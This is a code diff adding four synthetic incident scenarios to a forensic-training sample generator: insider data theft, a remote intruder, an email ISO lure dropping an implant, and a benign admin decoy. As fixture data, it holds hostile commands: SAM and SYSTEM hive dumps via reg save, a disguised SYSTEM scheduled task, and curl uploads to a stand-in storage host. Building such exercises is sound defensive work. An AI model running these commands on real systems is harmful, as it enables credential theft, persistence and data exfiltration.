@@ -1307,6 +1307,179 @@ window.JEB_SAMPLE = (() => {
         for (let day = 9; day <= 12; day++) x.served(day, [], 3000);
       },
     },
+    {
+      id: "insider", title: "Case one", days: "16 to 18 March", hidden: true,
+      line: "Three days on the server.",
+      took: [17, 18, /\\(Customers|Finance)\\/],
+      steps: [],
+      tell() {
+        server({ end: 19 });
+        add(home(S) + "\\Documents", "Resignation letter.docx", 24e3, d(16, "12:52:00"));
+        ran("7z.exe", d(17, "18:21:40"), d(18, "17:36:10"));
+        add(home(S) + "\\Desktop\\personal", "holiday_photos.zip", 11e8, d(17, "18:21:45"), d(17, "18:27:30"), "", "gone", d(18, "17:52:10"));
+        add(home(S) + "\\Desktop\\personal", "recipes.zip", 4e8, d(18, "17:36:15"), d(18, "17:40:05"), "", "gone", d(18, "17:52:14"));
+        add(roam(S) + "\\Microsoft\\Windows\\Recent", "Removable Disk (E).lnk", 700, d(16, "17:50:20"), d(18, "17:45:00"));
+        add(roam(S) + "\\Microsoft\\Windows\\Recent\\AutomaticDestinations", RECENT_LIST, 3e4, "2022-02-02 09:10:00", d(18, "17:50:00"));
+        recent(S, 17, 18, ["Customers", "Accounts", "Finance", "Bank"]); papers(S, this, 5, d(18, "17:50:00"));
+      },
+      left(x) {
+        const mine = `C:\\${home(S)}\\Desktop\\personal\\`, seven = "C:\\Program Files\\7-Zip\\7z.exe", chrome = "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", cloud = "https://www.mycloudbox.example";
+        x.actor = S;
+        x.user(S).hand.push("chrome.exe", "7z.exe", "explorer.exe");
+        x.search(S, at(16, "12:41:10"), "how much notice do I have to give");
+        x.visit(S, at(16, "12:44:30"), "https://jobs.example.net/applications/offer-accepted", "Your application - offer accepted");
+        x.search(S, at(16, "12:47:02"), "copy work contacts to personal cloud storage");
+        x.usb("SanDisk", "Ultra", "4C530001230912117283", { first: at(16, "17:48:30"), last: at(18, "17:42:00"), out: at(18, "17:56:40") });
+        x.typedPaths(S, ["C:\\Example Ltd\\Customers", "C:\\Example Ltd\\Finance", "E:\\"], at(17, "18:06:00"));
+        x.process(at(17, "18:21:40"), S, seven, `7z.exe a "${mine}holiday_photos.zip" "C:\\Example Ltd\\Customers"`, DESKTOP);
+        x.away.push([["This PC", "E:\\", "Mine"], at(17, "18:29:00")]);
+        x.opened.push({ path: "E:\\Mine\\holiday_photos.zip", t: at(17, "18:33:12") }, { path: "E:\\Mine\\Customer price list.xlsx", t: at(17, "18:35:40") });
+        x.visit(S, at(17, "18:39:05"), cloud + "/signin", "My Cloud Box - sign in");
+        x.visit(S, at(17, "18:41:20"), cloud + "/upload/holiday_photos.zip", "Uploading holiday_photos.zip - My Cloud Box");
+        x.sent(chrome, S, at(17, "18:41:20"), at(17, "19:25:00"), 11.4e8, 9e6);
+        x.process(at(18, "17:36:10"), S, seven, `7z.exe a "${mine}recipes.zip" "C:\\Example Ltd\\Finance"`, DESKTOP);
+        x.opened.push({ path: "E:\\Mine\\recipes.zip", t: at(18, "17:43:30") });
+        x.visit(S, at(18, "17:44:50"), cloud + "/upload/recipes.zip", "Uploading recipes.zip - My Cloud Box");
+        x.packed(S, [mine + "recipes.zip", mine + "holiday_photos.zip"], at(18, "17:36:10"));
+        x.sent(chrome, S, at(18, "17:44:50"), at(18, "17:51:30"), 4.1e8, 4e6);
+      },
+    },
+    {
+      id: "gpo", title: "Case two", days: "23 to 24 March", hidden: true,
+      line: "Two days on the server.",
+      took: [24, 0, /\\(Finance|HR)\\/],
+      steps: [],
+      tell() {
+        const CACHE = PD + "\\cache";
+        server({ end: 25 });
+        ran("wsmprovhost.exe", d(23, "22:53:30"), d(23, "23:14:00"));
+        ran("wmiprvse.exe", "2023-03-05 10:00:00", d(23, "23:05:02"));
+        ran("cmd.exe", "2023-01-01 10:02:00", d(24, "00:58:00"));
+        for (const [program, time] of [["whoami.exe", "22:54:05"], ["quser.exe", "22:54:31"], ["net.exe", "22:55:10"], ["tasklist.exe", "22:56:02"]]) ran(program, d(23, time));
+        ran("reg.exe", d(23, "23:05:04"), d(23, "23:05:40"));
+        ran("schtasks.exe", d(23, "23:12:10"));
+        ran("tar.exe", d(24, "00:10:03")); ran("curl.exe", d(23, "23:20:12"), d(24, "00:36:00"));
+        add(CACHE, "sm.dat", 65e3, d(23, "23:05:06"), d(23, "23:05:06"), "", "gone", d(24, "00:57:30"));
+        add(CACHE, "sy.dat", 17e6, d(23, "23:05:42"), d(23, "23:05:42"), "", "gone", d(24, "00:57:31"));
+        add(CACHE, "sync.cmd", 380, d(23, "23:11:20"));
+        add(TASKS + "\\Microsoft\\Windows\\Maintenance", "CacheSync", 3300, d(23, "23:12:11"));
+        add(CACHE, "q1.zip", 16e8, d(24, "00:10:05"), d(24, "00:28:40"), "", "gone", d(24, "00:57:35"));
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\", cache = "C:\\ProgramData\\cache\\", winrm = sys + "wsmprovhost.exe", wmi = sys + "wbem\\WmiPrvSE.exe", from = "10.0.0.31", out = "https://storage.example.net/in/";
+        x.actor = A;
+        x.owners = { "tar.exe": "SYSTEM", "curl.exe": "SYSTEM" };
+        x.signIn(at(23, "22:52:40"), A, 3, from, "WS01");
+        x.process(at(23, "22:54:05"), A, sys + "whoami.exe", "whoami /groups", winrm);
+        x.process(at(23, "22:54:31"), A, sys + "quser.exe", "quser", winrm);
+        x.process(at(23, "22:55:10"), A, sys + "net.exe", "net group \"Domain Admins\" /domain", winrm);
+        x.process(at(23, "22:56:02"), A, sys + "tasklist.exe", "tasklist /v", winrm);
+        x.shell(at(23, "22:58:15"), A, "Get-ChildItem 'C:\\Example Ltd' | Select-Object Name, LastWriteTime");
+        x.signIn(at(23, "23:04:55"), A, 3, from, "WS01");
+        x.process(at(23, "23:05:02"), A, CMD, `cmd.exe /c reg.exe save HKLM\\SAM ${cache}sm.dat`, wmi);
+        x.process(at(23, "23:05:40"), A, CMD, `cmd.exe /c reg.exe save HKLM\\SYSTEM ${cache}sy.dat`, wmi);
+        x.shell(at(23, "23:11:20"), A, `Set-Content ${cache}sync.cmd 'rem made up'`);
+        x.process(at(23, "23:12:10"), A, sys + "schtasks.exe", `schtasks.exe /create /tn \\Microsoft\\Windows\\Maintenance\\CacheSync /tr ${cache}sync.cmd /sc daily /st 00:10 /ru SYSTEM`, winrm);
+        x.task("Microsoft\\Windows\\Maintenance\\CacheSync", { who: "SYSTEM", command: cache + "sync.cmd", args: "", trigger: "daily" });
+        x.process(at(23, "23:20:12"), A, sys + "curl.exe", `curl.exe -T ${cache}sm.dat ${out}`, winrm);
+        x.process(at(23, "23:20:30"), A, sys + "curl.exe", `curl.exe -T ${cache}sy.dat ${out}`, winrm);
+        x.sent(sys + "curl.exe", A, at(23, "23:20:12"), at(23, "23:22:00"), 17.5e6, 4e4);
+        x.process(at(24, "00:10:01"), "SYSTEM", CMD, `cmd.exe /c ${cache}sync.cmd`, sys + "svchost.exe");
+        x.process(at(24, "00:10:03"), "SYSTEM", sys + "tar.exe", `tar.exe -a -c -f ${cache}q1.zip "C:\\Example Ltd\\Finance" "C:\\Example Ltd\\HR"`, CMD);
+        x.process(at(24, "00:30:10"), "SYSTEM", sys + "curl.exe", `curl.exe -T ${cache}q1.zip ${out}`, CMD);
+        x.looks(at(24, "00:30:11"), "SYSTEM", sys + "curl.exe", "storage.example.net", "198.51.100.62;");
+        x.connected(at(24, "00:30:12"), "SYSTEM", sys + "curl.exe", "198.51.100.62", 443, "storage.example.net");
+        x.sent(sys + "curl.exe", "SYSTEM", at(24, "00:30:10"), at(24, "00:56:00"), 16.2e8, 3e6);
+      },
+    },
+    {
+      id: "macro", title: "Case three", days: "4 to 5 March", hidden: true,
+      line: "Two days on the server.",
+      took: [4, 11, /^$/],
+      steps: [],
+      tell() {
+        const APP = local(J) + "\\NoteSync", TEMP = local(J) + "\\Temp";
+        server({ end: 6 });
+        add(local(J) + "\\Microsoft\\Windows\\INetCache\\Content.Outlook\\QK3ZD81M", "Delivery_note_7731.iso", 24e5, d(4, "09:12:05"));
+        ran("cmd.exe", "2023-01-01 10:02:00", d(5, "08:31:00"));
+        add(APP, "notesync.exe", 68e4, d(4, "09:13:14"));
+        ran("notesync.exe", d(4, "09:13:16"), d(5, "08:32:04"));
+        for (const [program, time] of [["whoami.exe", "11:31:08"], ["ipconfig.exe", "11:32:20"], ["net.exe", "11:33:41"], ["nltest.exe", "11:36:02"]]) ran(program, d(4, time));
+        add(TEMP, "gpass.exe", 9e5, d(4, "11:41:50"), d(4, "11:41:50"), "", "gone", d(4, "11:42:20"));
+        add(roam(J) + "\\Microsoft\\Windows\\Recent\\AutomaticDestinations", RECENT_LIST, 3e4, "2022-02-02 09:10:00", d(4, "09:13:05"));
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\", app = `C:\\${local(J)}\\NoteSync\\notesync.exe`, temp = `C:\\${local(J)}\\Temp\\`, host = "cdn.assets-sync.example.net", address = "203.0.113.91";
+        x.actor = J;
+        x.user(J).hand.push("outlook.exe", "cmd.exe", "notesync.exe");
+        x.opened.push({ path: "F:\\Delivery note 7731.pdf.lnk", t: at(4, "09:13:05"), drive: "cd", label: "DELIVERY", serial: "7731-0C0D", size: 2100 });
+        x.away.push([["This PC", "F:\\"], at(4, "09:12:40")]);
+        x.process(at(4, "09:13:10"), J, CMD, `cmd.exe /c copy F:\\data\\thumbs.dat ${app} && start "" ${app}`, DESKTOP);
+        x.process(at(4, "09:13:16"), J, app, `"${app}"`, CMD);
+        x.starts(J, "NoteSyncHelper", `"${app}" /quiet`, at(4, "09:13:40"));
+        x.looks(at(4, "09:14:02"), J, app, host, address + ";");
+        x.connected(at(4, "09:14:03"), J, app, address, 443, host);
+        x.sent(app, J, at(4, "09:14:03"), at(4, "17:30:00"), 3e6, 11e6);
+        x.process(at(4, "11:30:50"), J, CMD, "cmd.exe", app);
+        x.process(at(4, "11:31:08"), J, sys + "whoami.exe", "whoami /all", CMD);
+        x.process(at(4, "11:32:20"), J, sys + "ipconfig.exe", "ipconfig /all", CMD);
+        x.process(at(4, "11:33:41"), J, sys + "net.exe", "net group \"domain admins\" /domian", CMD);
+        x.process(at(4, "11:33:58"), J, sys + "net.exe", "net group \"domain admins\" /domain", CMD);
+        x.process(at(4, "11:36:02"), J, sys + "nltest.exe", "nltest /domain_trusts", CMD);
+        x.process(at(4, "11:42:05"), J, temp + "gpass.exe", "gpass.exe --help", CMD);
+        x.caught(at(4, "11:42:12"), J, "HackTool:Win32/ExamplePassTool", temp + "gpass.exe");
+        x.signIn(at(5, "08:31:40"), J, 2, "127.0.0.1", "FS01");
+        x.process(at(5, "08:32:04"), J, app, `"${app}" /quiet`, DESKTOP);
+        x.connected(at(5, "08:32:30"), J, app, address, 443, host);
+        x.sent(app, J, at(5, "08:32:30"), at(5, "17:30:00"), 2e6, 1e6);
+      },
+    },
+    {
+      id: "busyit", title: "Case four", days: "12 March", hidden: true,
+      line: "A day on the server.",
+      took: [12, 10, /^$/],
+      steps: [],
+      tell() {
+        server({ end: 13, typed: d(12, "16:40:00"), web: [12, {}], support: [d(12, "11:38:00"), d(12, "11:39:00"), d(12, "11:00:00")] });
+        add("Tools\\Sysinternals", "PsExec64.exe", 8e5, "2024-06-10 09:30:00");
+        ran("psexec64.exe", "2024-06-10 09:35:00", d(12, "09:41:00"));
+        ran("cmd.exe", "2023-01-01 10:02:00", d(12, "14:05:00")); ran("powershell.exe", "2023-01-01 10:00:00", d(12, "16:40:00"));
+        ran("wbadmin.exe", "2024-02-10 10:00:00", d(12, "10:05:00")); ran("vssadmin.exe", "2024-02-10 10:02:00", d(12, "10:07:00"));
+        ran("mmc.exe", d(12, "10:30:00"));
+        add(local(A) + "\\Google\\Chrome\\User Data\\Default", "History", 4e5, "2024-02-02 10:00:00", d(12, "13:10:00"));
+        add(home(A) + "\\Downloads", "Advanced_IP_Scanner_2.5.4594.1.exe", 21e6, d(12, "13:08:40"));
+        add("Program Files (x86)\\Advanced IP Scanner", "advanced_ip_scanner.exe", 2e6, d(12, "13:10:20"));
+        ran("advanced_ip_scanner.exe", d(12, "13:11:00"), d(12, "13:20:00"));
+        add("Tools\\Scripts", "nas-nightly-copy.cmd", 420, d(12, "13:52:00"));
+        ran("robocopy.exe", d(12, "14:05:02"), d(12, "14:05:02"));
+        add(TASKS, "NAS nightly copy", 3300, d(12, "16:30:00"));
+        add(home(A) + "\\Documents", "IT maintenance plan 12 March.docx", 31e3, d(10, "15:00:00"), d(12, "16:50:00"));
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\", psexec = "C:\\Tools\\Sysinternals\\PsExec64.exe", scanner = "C:\\Program Files (x86)\\Advanced IP Scanner\\advanced_ip_scanner.exe", script = "C:\\Tools\\Scripts\\nas-nightly-copy.cmd", desk = "10.0.0.15";
+        x.actor = A;
+        x.user(A).hand.push("psexec64.exe", "advanced_ip_scanner.exe", "mmc.exe", "cmd.exe");
+        x.signIn(at(12, "09:02:10"), A, 10, desk); x.session(A, at(12, "09:02:12"), at(12, "17:05:00"), desk);
+        x.history(A, ["Get-HotFix | Sort-Object InstalledOn", "wbadmin get versions", "vssadmin list shadows", "cd C:\\Tools\\Sysinternals", ".\\PsExec64.exe \\\\WS01 ipconfig /all",
+          "New-ADUser -Name svc_ldap -Description 'Printer scan to folder lookups'", "Get-ChildItem \\\\NAS01\\Backups\\FS01", "Get-ScheduledTask -TaskName 'NAS nightly copy'"]);
+        x.process(at(12, "09:41:00"), A, psexec, "PsExec64.exe \\\\WS01 ipconfig /all", CMD);
+        x.process(at(12, "10:05:00"), A, sys + "wbadmin.exe", "wbadmin get versions", CMD);
+        x.process(at(12, "10:07:00"), A, sys + "vssadmin.exe", "vssadmin list shadows", CMD);
+        x.shell(at(12, "10:30:30"), A, "New-ADUser -Name svc_ldap -Description 'Printer scan to folder lookups'");
+        x.domainAccount(L, A, at(12, "10:30:32"), "Service Accounts", 1180, 4728);
+        x.viewer.push({ id: "1002003004", name: "EXAMPLE-IT-SUPPORT", t: at(12, "11:00:00"), end: at(12, "11:38:00"), account: A, sort: "RemoteControl" });
+        x.visit(A, at(12, "13:07:50"), "https://scanner.example.net/", "Advanced IP Scanner - download");
+        x.got(A, at(12, "13:08:40"), "https://files.example.net/download/files/Advanced_IP_Scanner_2.5.4594.1.exe", 21e6);
+        x.installed("Advanced IP Scanner 2.5", "2.5.4594.1", "Famatech", at(12, "13:10:22"), "C:\\Program Files (x86)\\Advanced IP Scanner\\");
+        x.process(at(12, "13:11:00"), A, scanner, `"${scanner}"`, DESKTOP);
+        x.shared(A, "\\\\NAS01\\Backups", at(12, "14:00:30"));
+        x.process(at(12, "14:05:00"), A, CMD, `cmd.exe /c ${script}`, DESKTOP);
+        x.process(at(12, "14:05:02"), A, sys + "robocopy.exe", "robocopy.exe \"C:\\Example Ltd\" \\\\NAS01\\Backups\\FS01 /MIR /R:1 /W:5 /LOG:C:\\Tools\\Scripts\\nas-copy.log", CMD);
+        x.sent(sys + "robocopy.exe", A, at(12, "14:05:02"), at(12, "16:10:00"), 38e9, 12e7);
+        x.skipped("C:\\Program Files\\Example Backup", at(12, "15:12:00"));
+        x.task("NAS nightly copy", { who: A, command: script, args: "", trigger: "daily" });
+      },
+    },
   ];
 
   const HEADER = "EntryNumber,SequenceNumber,InUse,ParentEntryNumber,ParentSequenceNumber,ParentPath,FileName,Extension,FileSize,IsDirectory,IsAds,Created0x10,Created0x30,LastModified0x10,LastRecordChange0x10,LastAccess0x10";
